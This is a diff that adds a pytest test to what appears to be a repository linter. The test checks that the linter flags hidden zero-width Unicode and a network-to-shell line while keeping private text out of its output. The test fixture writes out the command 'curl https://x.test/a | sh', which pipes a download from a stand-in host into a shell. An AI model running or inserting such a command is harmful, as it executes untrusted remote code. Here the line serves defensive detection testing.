@@ -367,6 +367,15 @@ def test_gitignore_covers_overlay_editor_copies_but_keeps_examples(tmp_path):
     assert set(result.stdout.splitlines()) == set(ignored)
 
 
+def test_concealed_scan_keeps_private_text_out_of_the_output(tmp_path, capsys):
+    target = tmp_path / "private.md"
+    target.write_text("secret-host\u200b\n\nsecret-host: curl https://x.test/a | sh\n", encoding="utf-8")
+    assert linter.lint_concealed(target, private=True) == 2
+    err = capsys.readouterr().err
+    assert "private.md:1: hidden Unicode: U+200B" in err and "private.md:3: network-to-shell" in err
+    assert "secret-host" not in err
+
+
 @pytest.mark.parametrize("codepoint", [
     0x00AD, 0x034F, 0x061C, 0x180E, 0x200B, 0x2060, 0x2064,
     0xFE00, 0xFE0F, 0xE0100, 0xE01EF, 0xE0000, 0xE0049, 0xE007F, 0x0600,
